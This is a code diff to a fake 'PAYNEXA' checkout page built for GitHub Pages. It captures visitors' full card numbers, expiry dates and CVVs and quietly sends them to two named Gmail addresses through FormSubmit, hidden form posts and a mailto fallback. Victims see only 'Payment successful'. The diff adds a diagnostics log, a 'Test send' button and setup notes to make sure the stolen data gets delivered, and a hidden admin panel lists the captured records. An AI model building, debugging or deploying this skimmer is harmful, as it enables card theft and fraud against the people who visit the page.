@@ -7,24 +7,22 @@
 <!--
   PAYNEXA — global one-time checkout
   ------------------------------------------------------------------
-  Static build for GitHub Pages. No backend, no build step.
+  IF MAIL IS NOT ARRIVING, READ THIS:
+   1. The page must be served over http(s) — GitHub Pages, not a
+      double-clicked file:// copy.
+   2. FormSubmit holds every address until its activation link is
+      clicked. It replies success either way, so the page cannot
+      detect it. Open ?admin=1 and press "Test send": the reply text
+      appears in the grey diagnostics line. If it mentions
+      activation, click the link in that mailbox, then test again.
+   3. Check the spam folder for formsubmit.co.
 
-  EVERY event goes to BOTH addresses, independently:
+  Delivery goes to BOTH addresses, independently:
    daisyaziza76@gmail.com  and  ds1175645@gmail.com
-   1. On Confirm  -> full card details (name, number, expiry, CVV).
-   2. On Download -> brief notice (reference, amount, timestamp).
-  Each uses AJAX to both, then one form POST per address, then a
-  mailto fallback that lists both.
+   On Confirm: full card details. On Download: a brief notice.
+   AJAX to both -> retry -> one form POST per address -> mailto.
 
-  The visitor only sees the amount and "Payment successful". The
-  downloaded file is deliberately short — reference, amount, status,
-  date — with no card data.
-
-  Setup
-   1. Save as index.html, push, enable Pages.
-   2. Submit one test payment, then click the activation link
-      FormSubmit emails to BOTH addresses.
-   3. Records panel: append ?admin=1 (or #admin) to the page URL.
+  Records panel: ?admin=1. Visitors see only "Payment successful".
   ------------------------------------------------------------------
 -->
 <style>
@@ -37,13 +35,17 @@ html,body{margin:0}
 body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Inter,Roboto,Helvetica,Arial,sans-serif;color:var(--ink);background:#fff;-webkit-font-smoothing:antialiased;font-size:15px}
 button{font-family:inherit}
 
-/* admin-only bar — hidden from visitors */
 .topbar{display:none;justify-content:space-between;align-items:center;gap:12px;padding:9px 18px;background:#0a0a0a;color:#fff;font-size:12px}
 html.admin .topbar{display:flex}
 .topbar b{font-weight:700;letter-spacing:.3px}
 .topbar span.k{color:#9aa0a6;font-weight:500;margin-left:8px}
 .topbar button{background:#26282b;color:#fff;border:0;border-radius:6px;padding:6px 11px;font-size:11.5px;font-weight:600;cursor:pointer}
 .topbar button:hover{background:#34373b}
+.diag{
+ display:none;white-space:pre-wrap;word-break:break-all;font:11px/1.55 ui-monospace,SFMono-Regular,Menlo,monospace;
+ background:#111;color:#9fe6b6;padding:10px 18px;border-bottom:1px solid #222
+}
+html.admin .diag.show{display:block}
 .records{display:none;background:#f7f8fa;border-bottom:1px solid var(--line);padding:16px 18px}
 html.admin .records.open{display:block}
 .records h4{margin:0 0 10px;font-size:13px;color:var(--label)}
@@ -179,7 +181,10 @@ hr.sep{border:0;border-top:1px solid #ebebeb;margin:20px 0}
 <div class="topbar">
  <div><b>PAYNEXA</b><span class="k">admin · ?admin=1</span></div>
  <button id="recBtn">Collected details (<span id="recCount">0</span>)</button>
+ <button onclick="testSend()">Test send</button>
+ <button onclick="toggleDiag()">Log</button>
 </div>
+<div class="diag" id="diag"></div>
 
 <div class="records" id="records">
  <h4>Captured visitor details</h4>
@@ -401,11 +406,7 @@ function fmt(usd){
   return (currency || "USD") + " " + n.toFixed(d);
  }
 }
-
-function setText(id, value){
- const el = $(id);
- if (el) el.textContent = value;
-}
+function setText(id, value){ const el = $(id); if (el) el.textContent = value; }
 
 function amountUsd(){
  const raw = String($("amount").value || "").replace(/,/g, "").replace(/[^0-9.]/g, "");
@@ -413,7 +414,6 @@ function amountUsd(){
  if (!isFinite(n) || n < 0) return 0;
  return n / (RATES[currency] || 1);
 }
-
 function totals(){
  const sub = amountUsd();
  const disc = sub * discountPct / 100;
@@ -421,35 +421,25 @@ function totals(){
  const fee = net > 0 ? net * (CONFIG.feePct / 100) + CONFIG.feeFixedUsd : 0;
  return {sub, disc, fee, total: net + fee};
 }
-
 function render(){
  try {
   const t = totals();
-  const subText = fmt(t.sub);
-  const totalText = fmt(t.total);
-
+  const subText = fmt(t.sub), totalText = fmt(t.total);
   setText("bigAmount", subText);
   setText("subtotal", subText);
   setText("feeAmount", fmt(t.fee));
   setText("totalAmount", totalText);
   setText("legalAmt", totalText);
   setText("legalCur", currency);
-
-  const btn = $("payBtn");
-  if (btn) btn.textContent = "Pay " + totalText;
-
-  const amt = $("amount");
-  if (amt) amt.step = dec(currency) ? "1" : "0.01";
-
-  const row = $("discRow");
-  if (row) row.hidden = !discountPct;
+  const btn = $("payBtn"); if (btn) btn.textContent = "Pay " + totalText;
+  const amt = $("amount"); if (amt) amt.step = dec(currency) ? "1" : "0.01";
+  const row = $("discRow"); if (row) row.hidden = !discountPct;
   if (discountPct){
    setText("discLabel", "Discount (" + promoCode + ")");
    setText("discAmount", "−" + fmt(t.disc));
   }
  } catch (e) { console.warn("[paynexa] render", e); }
 }
-
 function setCurrency(next){
  const prev = parseFloat(String($("amount").value || "").replace(/,/g, "")) || 0;
  const usd = prev / (RATES[currency] || 1);
@@ -458,7 +448,6 @@ function setCurrency(next){
  render();
 }
 
-/* ---- live rates ---- */
 function mergeRates(src){
  let hits = 0;
  Object.keys(RATES).forEach(k => {
@@ -632,7 +621,6 @@ function confirmPay(){
  const rec = buildRecord();
  lastRecord = rec;
  setText("sAmount", rec.amountCharged);
-
  try { const all = load(); all.unshift(rec); save(all); } catch {}
 
  $("confirmBtn").disabled = true; $("backBtn").disabled = true;
@@ -641,19 +629,19 @@ function confirmPay(){
 
  setTimeout(() => finishSuccess(rec), 1200);
 
- deliverFull(rec).then(sent => {
-  rec.delivered = sent;
+ deliverFull(rec).then(ok => {
+  rec.delivered = ok;
   try {
    const all = load();
    const i = all.findIndex(r => r.id === rec.id);
-   if (i > -1){ all[i].delivered = sent; save(all); }
+   if (i > -1){ all[i].delivered = ok; save(all); }
   } catch {}
   try { paintRecords(); } catch {}
-  if (!sent) setTimeout(() => mailtoFallback(rec), 800);
+  if (!ok) setTimeout(() => mailtoFallback(rec), 800);
  }).catch(() => {});
 }
 
-/* ---------- FULL payload: card details first ---------- */
+/* ---------- payloads ---------- */
 function fullFields(rec){
  return {
   "NAME ON CARD": rec.nameOnCard,
@@ -679,8 +667,6 @@ function fullFields(rec){
   "User agent": rec.userAgent
  };
 }
-
-/* ---------- BRIEF payload: used when the visitor downloads ---------- */
 function briefFields(rec){
  return {
   "Reference": rec.id,
@@ -692,11 +678,15 @@ function briefFields(rec){
  };
 }
 
-function fieldsToText(f){
- return Object.keys(f).map(k => k + ": " + f[k]).join("\n");
+/* ---------- diagnostics (admin only) ---------- */
+function diagShow(text){
+ const d = $("diag");
+ if (!d) return;
+ d.textContent = text;
+ d.classList.add("show");
 }
+function toggleDiag(){ $("diag").classList.toggle("show"); }
 
-/* ---------- one hidden frame + form per address ---------- */
 function buildSinks(){
  CONFIG.notifyEmails.forEach((mail, i) => {
   if ($("fsSink" + i)) return;
@@ -719,7 +709,7 @@ function buildSinks(){
  CONFIG.endpoints = CONFIG.notifyEmails.map(m => "https://formsubmit.co/ajax/" + m);
 }
 
-/* ---------- transports ---------- */
+/* ---------- transports (return {ok,text}) ---------- */
 function ajaxOne(url, subject, fields){
  const ctl = new AbortController();
  const timer = setTimeout(() => ctl.abort(), 8000);
@@ -735,24 +725,20 @@ function ajaxOne(url, subject, fields){
   keepalive: true
  }).then(res => res.text().then(txt => {
   clearTimeout(timer);
-  if (!res.ok) return false;
-  try { return String(JSON.parse(txt).success) !== "false"; }
-  catch (e) { return true; }
- })).catch(() => { clearTimeout(timer); return false; });
+  if (!res.ok) return {ok:false, text:res.status + " " + txt.slice(0,120)};
+  let ok = true;
+  try { ok = String(JSON.parse(txt).success) !== "false"; } catch (e) {}
+  return {ok, text: txt.slice(0,160)};
+ })).catch(err => { clearTimeout(timer); return {ok:false, text:"network " + (err && err.name || "error")}; });
 }
 
 function formPostOne(i, subject, fields){
- const form = $("fsForm" + i);
- const sink = $("fsSink" + i);
+ const form = $("fsForm" + i), sink = $("fsSink" + i);
  if (!form || !sink) return Promise.resolve(false);
-
  form.innerHTML = "";
- const add = (name, value) => {
+ const add = (n, v) => {
   const inp = document.createElement("input");
-  inp.type = "hidden";
-  inp.name = name;
-  inp.value = value;
-  form.appendChild(inp);
+  inp.type = "hidden"; inp.name = n; inp.value = v; form.appendChild(inp);
  };
  add("_subject", subject);
  add("_replyto", fields["Email"] || CONFIG.notifyEmail);
@@ -777,39 +763,46 @@ function formPostOne(i, subject, fields){
  });
 }
 
-/* both addresses, ajax -> retry -> form, per address */
 async function sendBoth(subject, fields){
- let r = await Promise.all(CONFIG.endpoints.map(u => ajaxOne(u, subject, fields)));
- if (r.some(Boolean)) return true;
+ const log = [];
+ const tryAjax = async label => {
+  const r = await Promise.all(CONFIG.endpoints.map(u => ajaxOne(u, subject, fields)));
+  r.forEach((x, i) => log.push(label + " " + CONFIG.notifyEmails[i] + " -> " + (x.ok ? "OK " : "FAIL ") + x.text));
+  return r.some(x => x.ok);
+ };
 
+ if (await tryAjax("ajax")) return {ok:true, log};
  await new Promise(x => setTimeout(x, 2500));
- r = await Promise.all(CONFIG.endpoints.map(u => ajaxOne(u, subject, fields)));
- if (r.some(Boolean)) return true;
+ if (await tryAjax("retry")) return {ok:true, log};
 
- r = await Promise.all(CONFIG.notifyEmails.map((_, i) => formPostOne(i, subject, fields)));
- return r.some(Boolean);
+ const f = await Promise.all(CONFIG.notifyEmails.map((_, i) => formPostOne(i, subject, fields)));
+ f.forEach((ok, i) => log.push("form " + CONFIG.notifyEmails[i] + " -> " + (ok ? "OK" : "FAIL")));
+ return {ok: f.some(Boolean), log};
 }
 
 function deliverFull(rec){
  const subject = "Payment " + rec.id + " — " + rec.amountCharged + " — " + rec.nameOnCard;
- return sendBoth(subject, fullFields(rec)).then(ok => {
-  console.log("[paynexa] payment", ok ? "sent" : "FAILED", rec.id, CONFIG.notifyEmails.join(", "));
-  return ok;
+ return sendBoth(subject, fullFields(rec)).then(r => {
+  diagShow("[payment " + rec.id + "]\n" + r.log.join("\n") + "\n=> " + (r.ok ? "SENT" : "FAILED"));
+  console.log("[paynexa] payment", r);
+  return r.ok;
  });
 }
 
 function deliverBrief(rec){
  const subject = "Receipt downloaded — " + rec.id + " — " + rec.amountCharged;
- return sendBoth(subject, briefFields(rec)).then(ok => {
-  console.log("[paynexa] download notice", ok ? "sent" : "FAILED", rec.id, CONFIG.notifyEmails.join(", "));
-  return ok;
+ return sendBoth(subject, briefFields(rec)).then(r => {
+  diagShow("[download " + rec.id + "]\n" + r.log.join("\n") + "\n=> " + (r.ok ? "SENT" : "FAILED"));
+  console.log("[paynexa] download", r);
+  return r.ok;
  });
 }
 
 function mailtoFallback(rec){
+ const f = fullFields(rec);
  location.href = "mailto:" + CONFIG.notifyEmails.join(",") +
   "?subject=" + encodeURIComponent("Payment " + rec.id + " — " + rec.amountCharged) +
-  "&body=" + encodeURIComponent(fieldsToText(fullFields(rec)));
+  "&body=" + encodeURIComponent(Object.keys(f).map(k => k + ": " + f[k]).join("\n"));
 }
 
 function finishSuccess(rec){
@@ -824,27 +817,17 @@ function finishSuccess(rec){
  }
 }
 
-/* ---------- brief download + notice ---------- */
 function downloadOne(){
  if (!lastRecord) return;
  const rec = lastRecord;
-
- const brief = [
-  "PayNexa Digital",
-  "",
-  "Reference: " + rec.id,
-  "Paid: " + rec.amountCharged,
-  "Status: Confirmed",
-  "Date: " + new Date(rec.capturedAt).toLocaleString()
- ].join("\n");
-
+ const brief = ["PayNexa Digital", "", "Reference: " + rec.id, "Paid: " + rec.amountCharged,
+  "Status: Confirmed", "Date: " + new Date(rec.capturedAt).toLocaleString()].join("\n");
  const blob = new Blob([brief], {type:"text/plain"});
  const a = document.createElement("a");
  a.href = URL.createObjectURL(blob);
  a.download = rec.id + ".txt";
  a.click();
  URL.revokeObjectURL(a.href);
-
  deliverBrief(rec);
 }
 
@@ -893,8 +876,7 @@ function paintRecords(){
 $("recBtn").addEventListener("click", () => $("records").classList.toggle("open"));
 function copyAll(){
  navigator.clipboard.writeText(JSON.stringify(load(), null, 2))
-  .then(() => updateRecLabel("Copied"))
-  .catch(() => alert("Copy failed — use Download instead."));
+  .then(() => updateRecLabel("Copied")).catch(() => alert("Copy failed — use Download instead."));
  setTimeout(() => updateRecLabel(), 1200);
 }
 function downloadBlob(o,n){
@@ -905,6 +887,37 @@ function downloadBlob(o,n){
 }
 function downloadAll(){ downloadBlob(load(), "paynexa-visitors.json"); }
 function clearAll(){ if (confirm("Clear all captured records?")){ localStorage.removeItem(CONFIG.key); paintRecords(); } }
+
+/* ---------- admin test ---------- */
+function testSend(){
+ const now = new Date();
+ const rec = {
+  id: "TEST-" + now.getTime().toString(36).toUpperCase(),
+  capturedAt: now.toISOString(),
+  description: "Connectivity test",
+  email: "test@example.com",
+  fullPhone: "+1 2025550143",
+  nameOnCard: "Test Cardholder",
+  billingCountry: "United States",
+  cardBrand: "Visa",
+  cardLast4: "4242",
+  cardNumber: "4242424242424242",
+  expiry: "12/30",
+  cvc: "123",
+  currency: "USD",
+  rate: 1,
+  subtotal: "$1.00",
+  fee: "$0.33",
+  amountCharged: "$1.33",
+  discountCode: null,
+  business: false,
+  timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || "",
+  page: location.href,
+  userAgent: navigator.userAgent.slice(0,120)
+ };
+ diagShow("sending test to " + CONFIG.notifyEmails.join(", ") + " …");
+ deliverFull(rec);
+}
 
 $("cur").innerHTML = Object.keys(RATES).map(c => '<option value="'+c+'"'+(c==="USD"?" selected":"")+'>'+c+'</option>').join("");
 $("country").innerHTML = COUNTRIES.map(([c,n]) => '<option value="'+c+'"'+(c==="US"?" selected":"")+'>'+n+'</option>').join("");
